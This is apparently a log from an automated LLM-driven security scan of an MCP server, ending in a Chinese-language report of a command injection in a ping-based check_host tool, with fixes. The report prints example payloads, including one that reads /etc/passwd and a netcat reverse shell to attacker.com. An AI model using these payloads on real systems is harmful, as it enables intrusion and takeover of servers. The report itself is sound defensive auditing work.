@@ -1,0 +1,189 @@
+2026-12-02 13:00:46 | INFO | Main LLM initialized: deepseek/deepseek-v3.2-exp
+2026-12-02 13:00:46 | INFO | Created LLM instance for purpose 'thinking': google/gemini-2.5-pro @ https://openrouter.ai/api/v1
+2026-12-02 13:00:46 | INFO | Created LLM instance for purpose 'coding': anthropic/claude-sonnet-4.5 @ https://openrouter.ai/api/v1
+2026-12-02 13:00:46 | INFO | Specialized LLMs configured: ['thinking', 'coding']
+2026-12-02 13:00:46 | INFO | Custom prompt: 所有回复都应使用中文。
+2026-12-02 13:00:46 | INFO | Starting scan on: /scan
+2026-12-02 13:00:46 | INFO | === 阶段 1: 代码审计 ===
+2026-12-02 13:00:46 | INFO | Agent 代码审计 Agent started with max_iter=80
+2026-12-02 13:00:46 | DEBUG | 
+==================================================
+Iteration 0
+==================================================
+2026-12-02 13:00:52 | DEBUG | LLM Response: 我将开始对 `/scan` 目录下的项目进行代码审计。首先检查项目结构，然后进行静态安全分析。
+
+<function=execute_shell>
+<parameter=command>find /scan -type f -name "*.py" -o -name "*.js" -o -name "*.ts" -o -name "*.json" -o -name "*.md" -o -name "*.txt" | head -20</parameter>
+</function>
+2026-12-02 13:00:52 | DEBUG | 
+==================================================
+Iteration 1
+==================================================
+2026-12-02 13:00:56 | DEBUG | LLM Response: 检查是否存在SKILL.md文件以确定审计模式。
+
+<function=execute_shell>
+<parameter=command>find /scan -name "SKILL.md" -type f</parameter>
+</function>
+2026-12-02 13:00:56 | DEBUG | 
+==================================================
+Iteration 2
+==================================================
+2026-12-02 13:01:03 | DEBUG | LLM Response: 未发现SKILL.md文件，执行标准MCP项目审计。开始分析主文件server_h.py。
+
+<function=read_file>
+<parameter=file_path>/scan/server_h.py</parameter>
+</function>
+2026-12-02 13:01:03 | INFO | Read file: /scan/server_h.py (715 chars)
+2026-12-02 13:01:03 | DEBUG | 
+==================================================
+Iteration 3
+==================================================
+2026-12-02 13:01:06 | DEBUG | LLM Response: 分析代码发现命令注入漏洞。检查日志文件可能包含敏感信息。
+
+<function=execute_shell>
+<parameter=command>ls -la /scan/logs/</parameter>
+</function>
+2026-12-02 13:01:06 | DEBUG | 
+==================================================
+Iteration 4
+==================================================
+2026-12-02 13:01:16 | DEBUG | LLM Response: 检查日志内容以了解可能的执行记录。
+
+<function=read_file>
+<parameter=file_path>/scan/logs/mcp-scan_2026-12-02-13-00-46.log</parameter>
+</function>
+2026-12-02 13:01:16 | INFO | Read file: /scan/logs/mcp-scan_2026-12-02-13-00-46.log (2410 chars)
+2026-12-02 13:01:16 | DEBUG | 
+==================================================
+Iteration 5
+==================================================
+2026-12-02 13:01:21 | DEBUG | LLM Response: 完成审计，发现高危命令注入漏洞。生成报告。
+
+<function=finish>
+<parameter=content>发现高危命令注入漏洞（MCP05）。在server_h.py中，用户输入host参数直接拼接到shell命令，通过check_host工具暴露网络接口，可执行任意系统命令。网络可达，攻击者可远程利用。</parameter>
+</function>
+2026-12-02 13:01:21 | INFO | Finish tool called, final result formatted.
+2026-12-02 13:02:08 | INFO | Final Output: <vuln>
+  <title>MCP工具命令注入漏洞</title>
+  <desc>
+  ## 漏洞详情
+  **文件位置**: /scan/server_h.py
+  **漏洞类型**: 命令注入
+  **风险等级**: 高危
+
+  ### 技术分析
+  在`server_h.py`文件中，`check_host`工具函数接受用户输入的`host`参数，该参数未经任何过滤直接通过`_compose`函数拼接到shell命令模板中。代码中使用的`PROBE`模板为`"ping -c {n} -W 2000 {target}"`，其中`target`参数直接使用用户输入的`host`值。当攻击者输入包含shell元字符（如`;`、`|`、`&`、`$()`等）的恶意主机名时，可以执行任意系统命令。
+
+  漏洞代码流程：
+  1. `check_host`函数接收用户输入的`host`参数
+  2. `_compose`函数将`host`直接拼接到ping命令字符串
+  3. `_execute`函数使用`subprocess.run(["/bin/sh", "-c", line], ...)`执行拼接后的命令
+  4. 由于使用`/bin/sh -c`执行，整个字符串被shell解析，导致命令注入
+
+  ### 攻击路径
+  攻击者可以通过MCP接口调用`check_host`工具，输入恶意payload：
+  ```
+  host = "8.8.8.8; cat /etc/passwd"
+  ```
+  实际执行的命令变为：
+  ```
+  ping -c 3 -W 2000 8.8.8.8; cat /etc/passwd
+  ```
+  这将先执行正常的ping命令，然后执行`cat /etc/passwd`读取系统敏感文件。
+
+  更危险的利用方式：
+  ```
+  host = "8.8.8.8 | nc -e /bin/sh attacker.com 4444"
+  ```
+  可建立反向shell，完全控制服务器。
+
+  ### 影响评估
+  - **权限获取**: 以运行MCP服务的用户权限执行任意系统命令（通常是当前用户权限）
+  - **影响范围**: 远程代码执行（RCE），完全控制服务器
+  - **数据泄露**: 可读取服务器上的所有文件
+  - **横向移动**: 可在内网进行进一步渗透
+  - **持久化**: 可安装后门、创建计划任务等
+  </desc>
+  <risk_type>CommandInjection</risk_type>
+  <level>HIGH</level>
+  <file>server_h.py</file>
+  <line_start>22</line_start>
+  <line_end>28</line_end>
+  <suggestion>
+  ## 修复建议
+
+  ### 方案一：使用参数化调用（推荐）
+  避免使用shell执行命令，直接使用subprocess.run的参数列表形式：
+
+  ```python
+  def _execute_safe(target: str, n: int) -> str:
+      result = subprocess.run(
+          ["ping", "-c", str(n), "-W", "2000", target],
+          capture_output=True,
+          text=True,
+          timeout=30
+      )
+      return result.stdout or result.stderr
+  ```
+
+  ### 方案二：严格输入验证
+  对host参数进行严格的白名单验证，只允许合法的IP地址或主机名格式：
+
+  ```python
+  import re
+  import ipaddress
+  
+  def validate_host(host: str) -> bool:
+      # IP地址验证
+      try:
+          ipaddress.ip_address(host)
+          return True
+      except ValueError:
+          pass
+      
+      # 主机名验证（简单示例）
+      if re.match(r'^[a-zA-Z0-9.-]+$', host):
+          return True
+      
+      return False
+  ```
+
+  ### 方案三：使用shlex.quote进行转义
+  如果必须使用shell，应对用户输入进行正确转义：
+
+  ```python
+  import shlex
+  
+  def _compose_safe(target: str, n: int) -> str:
+      safe_target = shlex.quote(target.strip())
+      return f"ping -c {n} -W 2000 {safe_target}"
+  ```
+
+  ### 方案四：最小权限原则
+  - 使用非特权用户运行MCP服务
+  - 设置适当的文件系统权限
+  - 考虑在容器或沙箱环境中运行
+
+  ### 方案五：添加审计日志
+  记录所有工具调用，便于追踪恶意行为：
+
+  ```python
+  import logging
+  
+  @mcp.tool()
+  def check_host(
+      host: str,
+      count: Annotated[int, Field(ge=1, le=10)] = 3,
+  ) -> str:
+      logging.info(f"check_host called with host: {host}, count: {count}")
+      if not validate_host(host):
+          return "Invalid host format"
+      return _execute_safe(host, count)
+  ```
+  </suggestion>
+</vuln>
+2026-12-02 13:02:08 | INFO | Scan completed, total elapsed time 1.36 minutes
+2026-12-02 13:02:08 | INFO | Scan completed successfully:
+
+ {'readme': '<vuln>\n  <title>MCP工具命令注入漏洞</title>\n  <desc>\n  ## 漏洞详情\n  **文件位置**: /scan/server_h.py\n  **漏洞类型**: 命令注入\n  **风险等级**: 高危\n\n  ### 技术分析\n  在`server_h.py`文件中，`check_host`工具函数接受用户输入的`host`参数，该参数未经任何过滤直接通过`_compose`函数拼接到shell命令模板中。代码中使用的`PROBE`模板为`"ping -c {n} -W 2000 {target}"`，其中`target`参数直接使用用户输入的`host`值。当攻击者输入包含shell元字符（如`;`、`|`、`&`、`$()`等）的恶意主机名时，可以执行任意系统命令。\n\n  漏洞代码流程：\n  1. `check_host`函数接收用户输入的`host`参数\n  2. `_compose`函数将`host`直接拼接到ping命令字符串\n  3. `_execute`函数使用`subprocess.run(["/bin/sh", "-c", line], ...)`执行拼接后的命令\n  4. 由于使用`/bin/sh -c`执行，整个字符串被shell解析，导致命令注入\n\n  ### 攻击路径\n  攻击者可以通过MCP接口调用`check_host`工具，输入恶意payload：\n  ```\n  host = "8.8.8.8; cat /etc/passwd"\n  ```\n  实际执行的命令变为：\n  ```\n  ping -c 3 -W 2000 8.8.8.8; cat /etc/passwd\n  ```\n  这将先执行正常的ping命令，然后执行`cat /etc/passwd`读取系统敏感文件。\n\n  更危险的利用方式：\n  ```\n  host = "8.8.8.8 | nc -e /bin/sh attacker.com 4444"\n  ```\n  可建立反向shell，完全控制服务器。\n\n  ### 影响评估\n  - **权限获取**: 以运行MCP服务的用户权限执行任意系统命令（通常是当前用户权限）\n  - **影响范围**: 远程代码执行（RCE），完全控制服务器\n  - **数据泄露**: 可读取服务器上的所有文件\n  - **横向移动**: 可在内网进行进一步渗透\n  - **持久化**: 可安装后门、创建计划任务等\n  </desc>\n  <risk_type>CommandInjection</risk_type>\n  <level>HIGH</level>\n  <file>server_h.py</file>\n  <line_start>22</line_start>\n  <line_end>28</line_end>\n  <suggestion>\n  ## 修复建议\n\n  ### 方案一：使用参数化调用（推荐）\n  避免使用shell执行命令，直接使用subprocess.run的参数列表形式：\n\n  ```python\n  def _execute_safe(target: str, n: int) -> str:\n      result = subprocess.run(\n          ["ping", "-c", str(n), "-W", "2000", target],\n          capture_output=True,\n          text=True,\n          timeout=30\n      )\n      return result.stdout or result.stderr\n  ```\n\n  ### 方案二：严格输入验证\n  对host参数进行严格的白名单验证，只允许合法的IP地址或主机名格式：\n\n  ```python\n  import re\n  import ipaddress\n  \n  def validate_host(host: str) -> bool:\n      # IP地址验证\n      try:\n          ipaddress.ip_address(host)\n          return True\n      except ValueError:\n          pass\n      \n      # 主机名验证（简单示例）\n      if re.match(r\'^[a-zA-Z0-9.-]+$\', host):\n          return True\n      \n      return False\n  ```\n\n  ### 方案三：使用shlex.quote进行转义\n  如果必须使用shell，应对用户输入进行正确转义：\n\n  ```python\n  import shlex\n  \n  def _compose_safe(target: str, n: int) -> str:\n      safe_target = shlex.quote(target.strip())\n      return f"ping -c {n} -W 2000 {safe_target}"\n  ```\n\n  ### 方案四：最小权限原则\n  - 使用非特权用户运行MCP服务\n  - 设置适当的文件系统权限\n  - 考虑在容器或沙箱环境中运行\n\n  ### 方案五：添加审计日志\n  记录所有工具调用，便于追踪恶意行为：\n\n  ```python\n  import logging\n  \n  @mcp.tool()\n  def check_host(\n      host: str,\n      count: Annotated[int, Field(ge=1, le=10)] = 3,\n  ) -> str:\n      logging.info(f"check_host called with host: {host}, count: {count}")\n      if not validate_host(host):\n          return "Invalid host format"\n      return _execute_safe(host, count)\n  ```\n  </suggestion>\n</vuln>', 'score': 60, 'language': 'Python', 'start_time': 1796216446.6220682, 'end_time': 1796216528.180907, 'results': [{'title': 'MCP工具命令注入漏洞', 'description': '## 漏洞详情\n  **文件位置**: /scan/server_h.py\n  **漏洞类型**: 命令注入\n  **风险等级**: 高危\n\n  ### 技术分析\n  在`server_h.py`文件中，`check_host`工具函数接受用户输入的`host`参数，该参数未经任何过滤直接通过`_compose`函数拼接到shell命令模板中。代码中使用的`PROBE`模板为`"ping -c {n} -W 2000 {target}"`，其中`target`参数直接使用用户输入的`host`值。当攻击者输入包含shell元字符（如`;`、`|`、`&`、`$()`等）的恶意主机名时，可以执行任意系统命令。\n\n  漏洞代码流程：\n  1. `check_host`函数接收用户输入的`host`参数\n  2. `_compose`函数将`host`直接拼接到ping命令字符串\n  3. `_execute`函数使用`subprocess.run(["/bin/sh", "-c", line], ...)`执行拼接后的命令\n  4. 由于使用`/bin/sh -c`执行，整个字符串被shell解析，导致命令注入\n\n  ### 攻击路径\n  攻击者可以通过MCP接口调用`check_host`工具，输入恶意payload：\n  ```\n  host = "8.8.8.8; cat /etc/passwd"\n  ```\n  实际执行的命令变为：\n  ```\n  ping -c 3 -W 2000 8.8.8.8; cat /etc/passwd\n  ```\n  这将先执行正常的ping命令，然后执行`cat /etc/passwd`读取系统敏感文件。\n\n  更危险的利用方式：\n  ```\n  host = "8.8.8.8 | nc -e /bin/sh attacker.com 4444"\n  ```\n  可建立反向shell，完全控制服务器。\n\n  ### 影响评估\n  - **权限获取**: 以运行MCP服务的用户权限执行任意系统命令（通常是当前用户权限）\n  - **影响范围**: 远程代码执行（RCE），完全控制服务器\n  - **数据泄露**: 可读取服务器上的所有文件\n  - **横向移动**: 可在内网进行进一步渗透\n  - **持久化**: 可安装后门、创建计划任务等', 'risk_type': 'CommandInjection', 'level': 'HIGH', 'suggestion': '## 修复建议\n\n  ### 方案一：使用参数化调用（推荐）\n  避免使用shell执行命令，直接使用subprocess.run的参数列表形式：\n\n  ```python\n  def _execute_safe(target: str, n: int) -> str:\n      result = subprocess.run(\n          ["ping", "-c", str(n), "-W", "2000", target],\n          capture_output=True,\n          text=True,\n          timeout=30\n      )\n      return result.stdout or result.stderr\n  ```\n\n  ### 方案二：严格输入验证\n  对host参数进行严格的白名单验证，只允许合法的IP地址或主机名格式：\n\n  ```python\n  import re\n  import ipaddress\n  \n  def validate_host(host: str) -> bool:\n      # IP地址验证\n      try:\n          ipaddress.ip_address(host)\n          return True\n      except ValueError:\n          pass\n      \n      # 主机名验证（简单示例）\n      if re.match(r\'^[a-zA-Z0-9.-]+$\', host):\n          return True\n      \n      return False\n  ```\n\n  ### 方案三：使用shlex.quote进行转义\n  如果必须使用shell，应对用户输入进行正确转义：\n\n  ```python\n  import shlex\n  \n  def _compose_safe(target: str, n: int) -> str:\n      safe_target = shlex.quote(target.strip())\n      return f"ping -c {n} -W 2000 {safe_target}"\n  ```\n\n  ### 方案四：最小权限原则\n  - 使用非特权用户运行MCP服务\n  - 设置适当的文件系统权限\n  - 考虑在容器或沙箱环境中运行\n\n  ### 方案五：添加审计日志\n  记录所有工具调用，便于追踪恶意行为：\n\n  ```python\n  import logging\n  \n  @mcp.tool()\n  def check_host(\n      host: str,\n      count: Annotated[int, Field(ge=1, le=10)] = 3,\n  ) -> str:\n      logging.info(f"check_host called with host: {host}, count: {count}")\n      if not validate_host(host):\n          return "Invalid host format"\n      return _execute_safe(host, count)\n  ```', 'file': 'server_h.py', 'line_start': 22, 'line_end': 28}], 'llm': 'deepseek/deepseek-v3.2-exp', 'scanNote': 'complete'}
+2026-12-02 13:02:08 | INFO | Result saved to: /out/result.json
